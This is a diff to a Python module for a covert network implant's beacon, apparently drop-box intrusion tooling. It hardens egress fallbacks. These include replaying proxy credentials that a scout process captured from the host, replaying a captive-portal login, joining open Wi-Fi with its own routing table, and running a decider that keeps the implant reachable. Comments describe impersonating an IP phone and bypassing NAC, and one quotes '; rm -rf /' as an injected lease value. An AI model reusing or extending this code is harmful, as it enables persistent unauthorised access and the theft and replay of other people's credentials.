@@ -2259,6 +2259,20 @@ def _radio_lease(path: str) -> Tuple[str, int, str]:
     incomplete" is a failure the rung already knows how to roll back and
     "the lease says `; rm -rf /`" is not a reading this function should
     pass on.
+    **And the fields of one lease, not the newest of each.** dhclient
+    **appends** a block per lease, so a file that has been renewed holds
+    several -- and taking the newest `fixed-address` with the newest
+    `option subnet-mask` found anywhere in the file paired this address
+    with the mask of a network it was never on. A server that offers no
+    option 1 is enough to do it: `ip addr replace 10.0.5.77/16` on a /24
+    guest network claims 65534 addresses that are not there, and the
+    same pairing hands the rung a **gateway** out of the previous
+    network, which `ip route add default via` either refuses or
+    blackholes. The scan parser in `scout.py` made this exact ruling for
+    `BSS` blocks; a lease is the same shape. A last block that is a torn
+    write answers with no address, which is the failure the rung already
+    knows how to roll back -- and the right answer, because the block
+    before it describes a lease this attempt does not hold.
     """
     try:
         with open(path, "r") as handle:
@@ -2269,7 +2283,10 @@ def _radio_lease(path: str) -> Tuple[str, int, str]:
     prefix = 24
     for line in text.splitlines():
         line = line.strip().rstrip(";")
-        if line.startswith("fixed-address "):
+        if line.startswith("lease ") or line == "lease":
+            address = router = ""
+            prefix = 24
+        elif line.startswith("fixed-address "):
             address = line.split(None, 1)[1].strip()
         elif line.startswith("option routers "):
             router = line.split(None, 2)[2].strip().split(",")[0].strip()
@@ -2333,10 +2350,32 @@ _WAY_OUT_IDENTITY_NAME = "way_out_identity.json"
 # dhclient's lease, which rung 3 reads instead of letting dhclient's own
 # script act on it -- that script installs a default route, the one thing
 # the rung may never do. **Kept** after a successful attempt, because it
-# is the only record of which address the rung's source rule was installed
-# for that survives a restart of this process: see
-# `Beacon._radio_lease_address`.
+# carries the prefix the rollback needs for an address the kernel has no
+# rule for: `ip addr replace` succeeded and `ip rule add` did not, and
+# `ip addr del <address>/24` against a /22 lease leaves the address on
+# the interface. *Which* addresses this rung installed is asked of the
+# kernel and not of this file: see `Beacon._radio_installed`.
 _WAY_OUT_RADIO_LEASE_NAME = "way_out_radio.lease"
+# This rung's own `dhclient` pid file. Both of this project's DHCP
+# clients used dhclient's default -- `/var/run/dhclient.pid` -- and
+# `dhclient -r` ends whatever that file names, so rung 4's teardown
+# released *this* client and left its own renewing a lease taken under
+# the downstream host's identity. Under the state directory with the
+# lease, which is mode 0700 and the one place this design puts files.
+# **Not under the state directory**, which is `/opt/raccoon/state` and
+# survives a reboot. `dhclient -r` sends a signal to whatever pid the
+# file names, with no check of any kind -- measured -- and this rung
+# reads it at the *start* of every attempt now. An end of the beacon
+# that skips the rollback leaves the file naming a pid: SIGKILL after
+# `TimeoutStopSec`, an OOM kill, or a power cut on a drop box. After the
+# next boot that number belongs to something else. `/run` is tmpfs on
+# the images this ships on, which is the same reason `nac_bypass` keeps
+# its own there.
+_WAY_OUT_RADIO_PID = "/run/raccoon-radio.pid"
+# Where the kernel says what an interface is doing. A constant because
+# the rung's rollback has to tell a step it took from a state it found,
+# and a test cannot write under `/sys`.
+_RADIO_SYSFS = "/sys/class/net"
 _WAY_OUT_STATE_VERSION = 1
 _WAY_OUT_DOCUMENT_VERSION = 1
 _WAY_OUT_BORROW_VERSION = 1
@@ -2487,6 +2526,11 @@ _WAY_OUT_WHOLE = {
     "document_max_age_seconds": 30,
     "points_per_hour": 1,
     # Above the rows' own `points`, or the curve cannot move at all.
+    # **Not** the number that keeps the ladder reachable, which depends
+    # on the coefficient and the threshold as well:
+    # `_way_out_keeps_it_reachable` computes that and refuses with the
+    # arithmetic in the message. This floor catches 0 to 20, where the
+    # curve cannot move past the rows' own points at all.
     "points_max": 21,
     "risk_coefficient": 10,
 }
@@ -2528,6 +2572,19 @@ def read_way_out_policy(block) -> dict:
         return _way_out_policy(block)
     except ValueError as exc:
         logger.warning("The way out is off: %s", exc)
+        return _way_out_disabled()
+    except Exception as exc:
+        # **And anything else this reading can do**, because the promise
+        # above is the whole of why this function exists: a round found
+        # `ev_threshold: .inf` reaching `_way_out_least_points`, where
+        # `int(math.floor(inf))` raises `OverflowError` -- out of here,
+        # out of `main.py`'s one-second poller and out of the scout's
+        # `main()`, each under its own comment saying this cannot raise.
+        # The value is refused by its own reader now; this is the net
+        # under the next arithmetic somebody adds to a rule.
+        logger.warning(
+            "The way out is off: reading c2.way_out raised %s: %s",
+            type(exc).__name__, exc)
         return _way_out_disabled()
 
 
@@ -2637,6 +2694,71 @@ def _way_out_keeps_a_ladder(policy: dict) -> None:
                    points * success - coefficient * detect, threshold,
                    _way_out_least_coefficient(threshold, reach),
                    ", and this model's estimate" if reach else ""))
+    _way_out_keeps_it_reachable(policy)
+
+
+def _way_out_keeps_it_reachable(policy: dict) -> None:
+    """Refuse a configuration under which no rung can ever open.
+
+    The mirror of the rule above, and it was missing: that one asks
+    whether a loud rung starts available and **nothing** asked whether
+    any rung can be reached at all. `points_max` caps the curve, and the
+    floor it was given -- 21 -- was computed against the rows' own
+    `points` (20) instead of against the quietest rung's crossing: rung
+    2 needs `points * 0.5 > 33 * 0.35`, which is 23.1 with the shipped
+    coefficient and threshold. So `points_max: 21`, the lowest number
+    this reader accepts, closed the gate for ever -- and with
+    `c2.way_out` on, *every* verb of the decider is priced, including the
+    ones that worked before this feature existed. That is the exact harm
+    the comment on `points_per_hour`'s floor describes, through its
+    sibling setting. `risk_coefficient` and `ev_threshold` have no upper
+    bound and do the same from the other side.
+
+    At `points_max`, with no evidence modifier, the **quietest priced
+    rung** must cross. That is the weakest statement that keeps the
+    ladder a ladder, and deliberately not "every rung must cross": a
+    configuration under which the radio and the identity stay out of
+    reach for ever is one an operator may mean, and refusing it would
+    turn a cautious choice into a feature switched on and silently off.
+    A configuration where *nothing* can ever cross is the one nobody
+    means.
+    """
+    coefficient = float(policy["risk_coefficient"])
+    threshold = float(policy["ev_threshold"])
+    points = float(policy["points_max"])
+    rung = min(_WAY_OUT_ROW_OF)
+    row = _WAY_OUT_ROW_OF[rung]
+    _points, prior, detect = _WAY_OUT_ROWS[row]
+    if points * prior - coefficient * detect <= threshold:
+        raise ValueError(
+            "c2.way_out's numbers never let rung %d (%s) past the gate: at "
+            "its own ceiling of %g points, %g * %.2f - %.0f * %.2f = %.1f, "
+            "which does not exceed ev_threshold %.1f. However long this "
+            "implant stays dark the decider would decline every cycle -- "
+            "including the verbs that worked before the way out existed. "
+            "Raise points_max (at least %d with these rows), or lower "
+            "risk_coefficient or ev_threshold"
+            % (rung, row, points, points, prior, coefficient, detect,
+               points * prior - coefficient * detect, threshold,
+               _way_out_least_points(coefficient, threshold)))
+
+
+def _way_out_least_points(coefficient: float, threshold: float) -> int:
+    """The smallest whole `points_max` that leaves the quietest rung open.
+
+    A closed form for the same reason `_way_out_least_coefficient` is
+    one: this runs on the startup path of three processes and must not
+    be able to hang instead of printing its refusal.
+    """
+    _points, prior, detect = _WAY_OUT_ROWS[_WAY_OUT_ROW_OF[
+        min(_WAY_OUT_ROW_OF)]]
+    need = (coefficient * detect + threshold) / prior
+    # The `max` is unreachable through the rule -- it only fires when the
+    # operator's own ceiling already failed the inequality, which forces
+    # `need` above that ceiling -- and is kept because this is a reader
+    # anything may call: a suggestion has to be a number an operator can
+    # write, whatever it is handed.
+    return max(1, int(math.floor(need)) + 1)
 
 
 def _way_out_least_coefficient(threshold: float, reach: float = 0.0) -> int:
@@ -2725,6 +2847,31 @@ def _way_out_threshold(raw, points_max):
     if isinstance(raw, bool) or not isinstance(raw, (int, float)):
         raise ValueError("c2.way_out.ev_threshold is %r, which is not a "
                          "number" % (raw,))
+    # **And not every float is a number the gate can compare against.**
+    # `yaml` resolves `.nan` and `.inf`, and this is the one operator-
+    # written float that reaches the arithmetic: `NaN` makes every
+    # comparison False, so the decider declines every cycle for ever --
+    # exactly what `_way_out_keeps_it_reachable` exists to refuse, and
+    # invisible to it, because its own test is a comparison. `inf`
+    # reaches `_way_out_least_points`, where `int(math.floor(inf))`
+    # raises `OverflowError` out of a reader three processes call under
+    # docstrings that say it never raises. The three siblings of this
+    # value -- `_clamp_interval`, `_way_out_clamp`, `_way_out_stamp` --
+    # each guard non-finite numbers; this one did not.
+    try:
+        number = float(raw)
+    except (TypeError, ValueError, OverflowError):
+        raise ValueError("c2.way_out.ev_threshold is %r, which is not a "
+                         "number this gate can hold" % (raw,))
+    if number != number or number in (float("inf"), float("-inf")):
+        raise ValueError(
+            "c2.way_out.ev_threshold is %r, and %s, so the decider would "
+            "decline every cycle however long this implant stayed dark -- "
+            "including the verbs that worked before the way out existed"
+            % (raw,
+               "every comparison against NaN is false" if number != number
+               else "nothing the curve can reach is above an infinite "
+                    "threshold"))
     if raw < -points_max:
         raise ValueError(
             "c2.way_out.ev_threshold is %r, and anything below -%d is below "
@@ -3041,6 +3188,19 @@ def beacon_config_from_fallback(c2_cfg: dict, dropbox: bool = True,
             "c2.egress_decider, beside c2.fallback and not inside it. %s",
             "The block at c2.egress_decider is the one that was read"
             if "egress_decider" in c2_cfg else "The decider is off")
+    # And the same for the way out, which is the likelier of the two
+    # mistakes: the whole feature is about what to do when every fallback
+    # leg is dead, so `c2.fallback` is where a reader expects to write it.
+    # Nested there it leaves the beacon, the scout and `main.py`'s rung-4
+    # poller all off, with a complete and plausible block in the file and
+    # nothing in any log -- which is the one failure of this feature
+    # nobody can diagnose from a device they cannot reach.
+    if isinstance(fallback, dict) and "way_out" in fallback:
+        logger.warning(
+            "c2.fallback.way_out is not read: the block belongs at "
+            "c2.way_out, beside c2.fallback and not inside it. %s",
+            "The block at c2.way_out is the one that was read"
+            if "way_out" in c2_cfg else "The way out is off")
     # Not a transport, so not in the loop above. A policy that cannot be
     # used reads as off with its reason logged, and never raises: the
     # beacon is the access, and a refusal that stopped it would have cost
@@ -6402,6 +6562,43 @@ _EXTRA_HEADERS = {
 # Raising the value instead of hiding it keeps one number true everywhere:
 # what the beacon reports is what it waits.
 _MIN_INTERVAL = 10
+# And a ceiling, because the floor was the only bound. `yaml`'s `.inf`
+# and the `sleep` verb's `float("1e400")` both reach this as `inf` -- the
+# verb reports it as a success -- and a non-finite interval is not a
+# schedule: `int(inf)` raises `OverflowError`, and the way out's
+# arithmetic multiplies this number on the beacon thread inside a loop
+# with no guard of its own. A year is past every bound this design
+# reasons about (its worst case for an outage is a week), so a number
+# above it is refused rather than carried into arithmetic that cannot
+# hold it.
+_MAX_INTERVAL = 31536000
+
+
+def _interval_note(asked, honoured: float) -> str:
+    """Why the interval honoured is not the one asked for, in a clause.
+
+    Said rather than clamped in silence: clamping without saying so is
+    what made a healthy beacon look like a failing one for as long as
+    this project has existed -- it reported the number it was asked for
+    and honoured a different one. The ceiling re-opened that species in
+    the same sentence, because both messages named only the floor: an
+    operator who asked for thirty days was told the beacon kept a year
+    "because the floor is 10s".
+    """
+    if honoured == asked:
+        return ""
+    # `asked` is already a number at both call sites -- `float(parts[0])`
+    # in `sleep` and `int(...)/1000` in `reconfig` -- so there is no
+    # parse to guard here. `NaN` is the one value that reaches this
+    # having survived both of those.
+    number = float(asked)
+    if number != number:
+        return (" (asked %r, which is not an interval; %gs was kept)"
+                % (asked, honoured))
+    if number > _MAX_INTERVAL:
+        return (" (asked %gs; the ceiling is %ds, which is a year)"
+                % (number, _MAX_INTERVAL))
+    return " (asked %gs; the floor is %ds)" % (number, _MIN_INTERVAL)
 
 
 def _clamp_interval(value) -> float:
@@ -6409,11 +6606,21 @@ def _clamp_interval(value) -> float:
 
     A value below the floor is raised rather than kept, because the number
     held here is the one reported in every check-in.
+
+    Above the ceiling, and `NaN`, and a yaml integer no float can hold,
+    are **not** kept either: this number is multiplied out by the way
+    out's arithmetic and by `_jittered_sleep`, and `int(inf)` raises
+    where neither has a guard. `float(10 ** 400)` raises `OverflowError`
+    rather than returning `inf`, which this did not catch at all.
     """
     try:
         asked = float(value)
-    except (TypeError, ValueError):
+    except (TypeError, ValueError, OverflowError):
         return 300.0
+    if asked != asked:                              # NaN
+        return 300.0
+    if asked > _MAX_INTERVAL:
+        return float(_MAX_INTERVAL)
     return asked if asked >= _MIN_INTERVAL else float(_MIN_INTERVAL)
 
 
@@ -10337,25 +10544,17 @@ class Beacon:
             return ("[error] Nothing to select %r from: discovery found no "
                     "proxy on this host" % target)
 
-        chosen = None
-        if target.isdecimal():
-            index = int(target)
-            if not 1 <= index <= len(candidates):
+        chosen = self._egress_proxy_named(target, candidates)
+        if chosen is None:
+            if target.isdecimal():
                 return ("[error] There is no discovered proxy %s: the list "
                         "holds %d, numbered 1 to %d. 'egress rediscover' "
                         "prints it." % (target, len(candidates),
                                         len(candidates)))
-            chosen = candidates[index - 1]
-        else:
-            for candidate in candidates:
-                if candidate.get("url") == target:
-                    chosen = candidate
-                    break
-            if chosen is None:
-                return ("[error] %r is not a proxy discovery found on this "
-                        "host, and this verb selects only from that list. "
-                        "What it holds:\n%s"
-                        % (target, self._proxy.summary()))
+            return ("[error] %r is not a proxy discovery found on this "
+                    "host, and this verb selects only from that list. "
+                    "What it holds:\n%s"
+                    % (target, self._proxy.summary()))
 
         if chosen.get("is_pac"):
             # Refused for the reason `_init_proxy` filters these out
@@ -10525,19 +10724,62 @@ class Beacon:
         written = loaded.get("written")
         state = self._way_out_read(_WAY_OUT_STATE_NAME,
                                    _WAY_OUT_STATE_VERSION) or {}
-        opened = state.get("opened")
-        if (isinstance(written, (int, float))
-                and not isinstance(written, bool)
-                and isinstance(opened, (int, float))
-                and not isinstance(opened, bool)
-                and written < opened):
+        opened = self._way_out_stamp(state.get("opened"))
+        stamped = self._way_out_stamp(written)
+        if stamped is not None and opened is not None and stamped < opened:
             return None, ("[error] Not borrowing %s: the scout's %s was "
                           "written %.0f s before this stuck window opened, "
                           "so it is a previous outage's capture and the "
                           "scout that took it is no longer publishing. "
                           "Nothing was changed."
-                          % (what, _WAY_OUT_BORROW_NAME, opened - written))
+                          % (what, _WAY_OUT_BORROW_NAME, opened - stamped))
         return loaded, ""
+
+    @staticmethod
+    def _borrowable_credentials(borrow: dict) -> List[dict]:
+        """The captured credentials that carry a password, in order.
+
+        One owner, because two places ask: the verb, which selects from
+        it, and `_egress_nothing_to_work_on`, which declines the cycle
+        when it is empty rather than spending an attempt of the window's
+        budget on a refusal nothing can change. An NTLM or Negotiate
+        header is a challenge-response and carries no password.
+
+        Shape-checked for the reason `_radio_seen_ssids` is: this is a
+        different process's JSON, it is reached from the decline --
+        `_egress_task`, outside the `try` `_egress_act` wraps
+        `_exec_egress` in -- and `_beacon_loop` is a bare thread target,
+        so a `credentials` that is a scalar would have cost the implant
+        its loop rather than one attempt.
+
+        **`kind` is required because the verb reads it**, in the sentence
+        it answers with once the proxy and the header are installed. It
+        was not, so an entry with a password and no `kind` was borrowed
+        -- session proxied, `Proxy-Authorization` set -- and *then* the
+        verb raised `KeyError`, which the decider reports as a failed
+        attempt. The owner of "usable" owns the whole shape the verb
+        consumes, or the two disagree about a credential belonging to a
+        third party.
+        """
+        entries = borrow.get("credentials")
+        if not isinstance(entries, list):
+            return []
+        return [entry for entry in entries
+                if isinstance(entry, dict) and entry.get("secret")
+                and entry.get("user") and entry.get("where")
+                and entry.get("kind")]
+
+    @staticmethod
+    def _replayable_portal(borrow: dict) -> Optional[dict]:
+        """The portal request the rung can replay, or None. One owner."""
+        portal = borrow.get("portal")
+        if not isinstance(portal, dict):
+            return None
+        url = portal.get("url")
+        if (not isinstance(url, str) or not url.startswith("http://")
+                or not isinstance(portal.get("body"), str)):
+            return None
+        return portal
 
     def _egress_credential(self, target: str) -> str:
         """Borrow a credential the host handed over in the clear.
@@ -10559,41 +10801,34 @@ class Beacon:
             return refusal
         entries = [entry for entry in (borrow.get("credentials") or [])
                    if isinstance(entry, dict)]
-        usable = [entry for entry in entries
-                  if entry.get("secret") and entry.get("user")
-                  and entry.get("where")]
+        usable = self._borrowable_credentials(borrow)
         if not usable:
-            # Said as what it is. An NTLM or Negotiate header is a
-            # challenge-response and carries no password to borrow, so a
-            # verb that selected one would spend an attempt on a
-            # credential with an empty secret.
+            # Said as what it is, and **what is missing** rather than one
+            # guess at it: the usual reason is that an NTLM or Negotiate
+            # header is a challenge-response carrying no password, so a
+            # verb that selected one would spend an attempt on an empty
+            # secret -- but the owner requires four fields, and naming the
+            # password for all four sent a reader to the scout's capture
+            # when the answer was a malformed document.
             kinds = sorted({str(entry.get("kind", "?")) for entry in entries})
             return ("[error] Not borrowing a credential: the scout has "
-                    "captured %d, none of them usable%s. A proxy-NTLM or "
-                    "proxy-Negotiate header is a challenge-response and "
-                    "carries no password. Nothing was changed."
+                    "captured %d, none of them usable%s. One is usable when "
+                    "it carries all four of a kind, an account, a password "
+                    "and the proxy it was sent to%s. Nothing was changed."
                     % (len(entries),
-                       " (" + ", ".join(kinds) + ")" if kinds else ""))
+                       " (" + ", ".join(kinds) + ")" if kinds else "",
+                       "; a proxy-NTLM or proxy-Negotiate header is a "
+                       "challenge-response and carries no password"))
 
-        chosen = None
-        if not target:
-            chosen = usable[0]
-        elif target.isdecimal():
-            index = int(target)
-            if not 1 <= index <= len(usable):
+        chosen = self._egress_credential_named(target, usable)
+        if chosen is None:
+            if target.isdecimal():
                 return ("[error] There is no usable credential %s: the scout "
                         "has %d, numbered 1 to %d."
                         % (target, len(usable), len(usable)))
-            chosen = usable[index - 1]
-        else:
-            for entry in usable:
-                if entry.get("user") == target:
-                    chosen = entry
-                    break
-            if chosen is None:
-                return ("[error] %r is not an account the scout captured, "
-                        "and this verb selects only from what it did. "
-                        "Nothing was changed." % target)
+            return ("[error] %r is not an account the scout captured, "
+                    "and this verb selects only from what it did. "
+                    "Nothing was changed." % target)
 
         # The proxy as a bare URL, and the credential as a header.
         #
@@ -10631,18 +10866,14 @@ class Beacon:
         borrow, refusal = self._egress_borrow("a captive portal's answer")
         if borrow is None:
             return refusal
-        portal = borrow.get("portal")
-        if not isinstance(portal, dict):
+        portal = self._replayable_portal(borrow)
+        if portal is None:
             return ("[error] Not answering a captive portal: the scout has "
-                    "not seen the host get past one, so there is nothing to "
-                    "replay. Nothing was changed.")
+                    "not seen the host get past one, or its record of it is "
+                    "%r, which this verb cannot replay. Nothing was "
+                    "changed." % (borrow.get("portal"),))
         url = portal.get("url")
         body = portal.get("body")
-        if (not isinstance(url, str) or not url.startswith("http://")
-                or not isinstance(body, str)):
-            return ("[error] Not answering a captive portal: the scout's "
-                    "record of it is %r, which this verb cannot replay. "
-                    "Nothing was changed." % (portal,))
         content_type = portal.get("content_type") or \
             "application/x-www-form-urlencoded"
         session = self._proxy_session or self._bound_session()
@@ -10675,6 +10906,24 @@ class Beacon:
     # Its own routing table and nothing else's. 100 because the kernel's own
     # names stop at 255 and local/main/default occupy 255/254/253.
     _RADIO_TABLE = "100"
+    # And its own rule **priority**, which is what makes "nothing else's"
+    # true rather than hoped for. The rollback asks the kernel which
+    # addresses this rung installed, and it asked "which addresses have a
+    # rule into table 100" -- but 100 is the number every Linux
+    # policy-routing document uses as its example, nothing reserves it,
+    # and an operator who had `ip rule add from <their address> table
+    # 100` on the radio had it deleted by a rollback whose sentence says
+    # it undid only its own steps. That is the `addr flush` this rung
+    # refuses, by another route. A rule added with an explicit `pref` is
+    # a rule this rung can ask for by name: `ip rule show table 100 pref
+    # 29999` lists ours and not theirs -- measured, including on a host
+    # where something has *named* table 100 in `rt_tables.d`, which is
+    # the other half of the same finding. A rule added with no `pref`
+    # lands one below the lowest in use (29998 beside ours, measured), so
+    # the operator's own additions stay out of this number too; and two
+    # of this rung's own addresses may share it, which `ip rule add`
+    # allows for different selectors and refuses for an identical rule.
+    _RADIO_RULE_PREF = "29999"
     # The association and the lease, each in seconds. Short on purpose: this
     # runs on the beacon thread, and a `dhclient` that never returned would
     # cost the implant its loop.
@@ -10723,6 +10972,41 @@ class Beacon:
                           "capturing on it" % ", ".join(usb))
         return None, "no wireless interface on this host"
 
+    @staticmethod
+    def _radio_seen_ssids(document: dict) -> List[dict]:
+        """Every SSID the scout's document names, in its order.
+
+        Shape-checked like `_way_out_absorb_flags`, the other owner of
+        this field, and for a reason that only became true when this was
+        extracted: it used to run inside `_egress_radio`, reached through
+        `_exec_egress`, which `_egress_act` wraps in a `try`. It now also
+        runs from `_egress_nothing_to_work_on` -> `_egress_task` ->
+        `_egress_act`, **outside** that `try`, and `_beacon_loop` is a
+        bare thread target with no guard -- so a `tap` of the wrong shape
+        would have cost the implant its loop, which is the access.
+        """
+        tap = document.get("tap")
+        if not isinstance(tap, dict):
+            return []
+        names = tap.get("ssids")
+        if not isinstance(names, list):
+            return []
+        return [entry for entry in names
+                if isinstance(entry, dict) and entry.get("ssid")]
+
+    def _radio_open_ssids(self, document: dict) -> List[str]:
+        """The open ones, which are the only ones this rung may take.
+
+        One owner, because two places ask: the verb, which associates
+        with the first of them, and `_egress_nothing_to_work_on`, which
+        declines the cycle when there are none rather than spending an
+        attempt of the window's budget. On a corporate floor every SSID
+        carries the Privacy bit, so "none open" is the ordinary case and
+        it was costing the whole budget every window.
+        """
+        return [entry["ssid"] for entry in self._radio_seen_ssids(document)
+                if entry.get("open")]
+
     def _egress_radio(self, target: str) -> str:
         """Associate with an open SSID and route this implant's own traffic.
 
@@ -10740,10 +11024,8 @@ class Beacon:
             return ("[error] Not using this implant's own radio: there is no "
                     "fresh scout document, so no SSID has been seen. "
                     "Nothing was changed.")
-        seen = [entry for entry in
-                ((document.get("tap") or {}).get("ssids") or [])
-                if isinstance(entry, dict) and entry.get("ssid")]
-        openly = [entry["ssid"] for entry in seen if entry.get("open")]
+        seen = self._radio_seen_ssids(document)
+        openly = self._radio_open_ssids(document)
         if target:
             if target not in openly:
                 return ("[error] %r is not an SSID the scout saw open: it "
@@ -10769,6 +11051,17 @@ class Beacon:
                 return output or ("%s exited %d" % (argv[0], code))
             return ""
 
+        # **Was it already up?** The rollback downs this interface, and
+        # it used to do so whatever the rung found -- so one failed
+        # attempt left the radio down, the scout's `iw dev <iface> scan`
+        # answers nothing on a down interface, and the gate then declines
+        # `radio` for "no open SSID" before the verb that would bring it
+        # up again ever runs. Rung 3 was gone for the rest of the
+        # deployment, including after rung 4 burned the port, which round
+        # nine ruled is exactly when it is the only thing left. And an
+        # interface this rung never raised may be carrying an operator's
+        # own management address, which this verb's own comment posits.
+        self._radio_raised = not self._radio_is_up(iface)
         failure = step(["ip", "link", "set", iface, "up"])
         if failure:
             return self._radio_rollback(
@@ -10789,8 +11082,21 @@ class Beacon:
         # `-1` is one attempt and then give up, and `-sf /bin/true` is the
         # whole point: dhclient's default script installs a **default
         # route**, which is the one thing this rung may never do.
+        # `-pf` as well, for the reason the constant gives: the default
+        # pid file is shared with rung 4's client, and a release reads it
+        # to find the client to end.
+        #
+        # **And the previous attempt's client is released first.**
+        # `dhclient` overwrites a pid file rather than refusing to start
+        # beside a live client, so a repeat of this rung -- which the
+        # page calls the ordinary case -- left the earlier daemon running
+        # with nothing on the device naming it any more: one orphan per
+        # attempt, renewing on the guest SSID for the life of the device,
+        # and the rollback's release could only ever end the last one.
+        self._radio_release(iface)
         failure = step(["dhclient", "-1", "-sf", "/bin/true", "-lf", lease,
-                        iface])
+                        "-pf", _WAY_OUT_RADIO_PID, iface])
+        self._radio_private()
         if failure:
             return self._radio_rollback(
                 iface, None, "DHCP on %s failed: %s" % (iface, failure))
@@ -10818,29 +11124,32 @@ class Beacon:
                         "dev", iface, "table", self._RADIO_TABLE])
         if failure:
             return self._radio_rollback(
-                iface, address, "the scoped route could not be installed: %s"
-                % failure, prefix=prefix)
+                iface, address,
+                "the scoped route could not be installed: %s" % failure)
         # `ip rule` has no `replace` and stacks silently, so the rule is
         # removed before it is added. A delete of a rule that is not there
         # is a non-zero exit and nothing else.
-        step(["ip", "rule", "del", "from", address, "table",
-              self._RADIO_TABLE])
-        failure = step(["ip", "rule", "add", "from", address, "table",
-                        self._RADIO_TABLE])
+        #
+        # **With this rung's own priority**, which is how the rollback
+        # tells its rules from an operator's: see `_RADIO_RULE_PREF`.
+        step(self._radio_rule("del", address))
+        failure = step(self._radio_rule("add", address))
         if failure:
             return self._radio_rollback(
-                iface, address, "the source rule could not be installed: %s"
-                % failure, prefix=prefix)
+                iface, address,
+                "the source rule could not be installed: %s" % failure)
         # And the thing that makes the rule mean something: every socket
         # this implant opens from now on leaves by that address, so the
         # rule matches and the table-100 route is the one taken. Without
         # this the rung installed a route nothing could ever select.
         self._way_out_bind(address)
         # The lease stays, in the 0700 directory with the rest of the
-        # handoff, and it is not litter: it is the only record of which
-        # address this rung's source rule was installed for that survives
-        # a restart of this process, so a later rollback can remove a rule
-        # it did not install. See `_radio_lease_address`.
+        # handoff, and it is not litter: it carries the **prefix**, and a
+        # rollback has to delete an address the kernel may have no rule
+        # for -- `ip addr replace` succeeded and `ip rule add` did not --
+        # where `ip addr del <address>/24` against a /22 lease leaves the
+        # address on the interface. *Which* addresses this rung installed
+        # is asked of the kernel instead: see `_radio_installed`.
         return ("Radio associated: %s on %s as %s, with its default route in "
                 "table %s and a source rule for %s -- this implant's own "
                 "traffic only, and never the host's. Not a test of the way "
@@ -10848,7 +11157,19 @@ class Beacon:
                 % (ssid, iface, address, self._RADIO_TABLE, address))
 
     def _radio_rollback(self, iface: str, address: Optional[str],
-                        problem: str, prefix: int = 24) -> str:
+                        problem: str) -> str:
+        """`_radio_rollback_report`'s sentence, for a caller that wants only it.
+
+        Six of the radio verb's seven failure paths `return` this
+        directly. Rung 4 and nothing else needs the second half of the
+        answer -- whether there *was* anything to roll back -- because it
+        has a sentence of its own to write about it.
+        """
+        answer, _rolled = self._radio_rollback_report(iface, address, problem)
+        return answer
+
+    def _radio_rollback_report(self, iface: str, address: Optional[str],
+                               problem: str) -> Tuple[str, bool]:
         """Undo the whole rung, not only this attempt's steps, and say why.
 
         Part of the rung and not a follow-up: a half-configured radio is
@@ -10861,25 +11182,222 @@ class Beacon:
         rule and its table-100 route behind. The commands are idempotent:
         deleting a rule that is not there is a non-zero exit and nothing
         else, and `_radio_run` reports rather than raises.
+
+        **Including the one whose effect is a process.** `-1` bounds the
+        first acquisition and does not stop `dhclient` daemonising once
+        it has a lease, and nothing here ended it -- so every attempt
+        left a client renewing on the guest SSID for the life of the
+        device, from an unknown MAC, with its own hostname in option 12,
+        after a rollback whose own sentence says every step was undone.
+        The release goes first, while the interface still has the
+        address it is releasing.
+
+        The answer is `(sentence, rolled)`, and `rolled` is False when
+        there was nothing to roll back: rung 4 appended a sentence
+        saying the radio rung had been rolled back **first**, on the
+        strength of having called this, and that sentence went into the
+        trail on the one attempt where the refusal below had rolled
+        nothing back at all.
         """
+        if not iface:
+            # **Refused here rather than at the caller**, which is the
+            # ruling this method already made about the prefix: rung 4
+            # called it as `_radio_rollback(iface or "", ...)` while
+            # `Beacon.stop()` guarded the identical call with `if
+            # iface:`, so with the radio gone from sysfs three commands
+            # went out with no device at all and the release returned
+            # early -- no `dhclient -r`, and an answer that said every
+            # step had been rolled back. The bind is still dropped,
+            # because that is this process's own and does not need a
+            # device.
+            self._way_out_bind("")
+            logger.warning(
+                "way out: the radio rung cannot be rolled back because "
+                "this host has no wireless interface any more (%s). The "
+                "source bind is dropped; an association, an address and a "
+                "DHCP client may be left on it", problem)
+            return ("[error] Not using this implant's own radio: %s. There "
+                    "is no wireless interface left to roll back, so the "
+                    "source bind was dropped and nothing else could be."
+                    % problem, False)
+        self._radio_release(iface)
+        # **The prefix out of the lease, not a parameter.** It was one,
+        # defaulting to 24, and a caller added later forgot it -- so the
+        # rollback ran `ip addr del <address>/24` against a /22 lease,
+        # which the kernel answers "Address not found" to, leaving the
+        # address on the interface after the sentence that says every
+        # step was rolled back. The lease is the file this rung keeps for
+        # exactly this question, and reading it here means no caller can
+        # get it wrong.
+        leased, prefix, _router = _radio_lease(
+            self._way_out_path(_WAY_OUT_RADIO_LEASE_NAME))
         self._radio_run(["ip", "route", "flush", "table", self._RADIO_TABLE],
                         timeout=self._RADIO_TIMEOUT)
-        for candidate in [address] + self._radio_lease_address(address):
-            if candidate:
-                self._radio_run(["ip", "rule", "del", "from", candidate,
-                                 "table", self._RADIO_TABLE],
-                                timeout=self._RADIO_TIMEOUT)
-        if address:
-            self._radio_run(["ip", "addr", "del", "%s/%d" % (address, prefix),
+        # The address comes off in the **same** loop as the rule, and for
+        # the same reason the loop exists: an attempt that failed before
+        # it had an address of its own -- the DHCP arm is the ordinary
+        # case, a guest network that stops answering -- was called with
+        # `address=None`, so the `ip addr del` was skipped and the
+        # *previous* attempt's address stayed configured on the radio
+        # after the sentence that says every step was rolled back. Its
+        # lease had just been released, so the server believes that
+        # address is free and will hand it to another client: a duplicate
+        # address on an open network, from a device impersonating an IP
+        # phone, with no rule and no route so nothing of this implant's
+        # can even use it.
+        # **Every address this rung has on the interface**, by the
+        # kernel's own record of it -- the source rules into this rung's
+        # own table -- each at the prefix the kernel says it has. `ip
+        # addr replace B` does not remove `A` and `ip rule add from B`
+        # does not remove `from A`, so a repeat that landed elsewhere
+        # left the first address configured with its lease already
+        # released: a duplicate address on an open network from a device
+        # impersonating an IP phone.
+        #
+        # **And the address the lease names**, which is the set the rule
+        # reader cannot see: an `ip rule del` that succeeds with an `ip
+        # addr del` that does not -- the kernel refusing it, or the
+        # prefix read failing so `bits` is None -- leaves an address with
+        # no rule into this table, and the *next* rollback then reports
+        # the interface clean. The lease is the file this rung keeps for
+        # exactly that question, which `docs/WAY_OUT.md` already says,
+        # and `dhclient -r` keeps its `fixed-address` and its mask in the
+        # release block it appends -- measured. So it is read back here
+        # as well as for the prefix.
+        candidates = self._radio_installed(iface) or []
+        known = [found for found, _bits in candidates]
+        for extra in (address, leased):
+            if extra and extra not in known:
+                candidates.append((extra, prefix))
+                known.append(extra)
+        for candidate, bits in candidates:
+            if not candidate:
+                continue
+            self._radio_run(self._radio_rule("del", candidate),
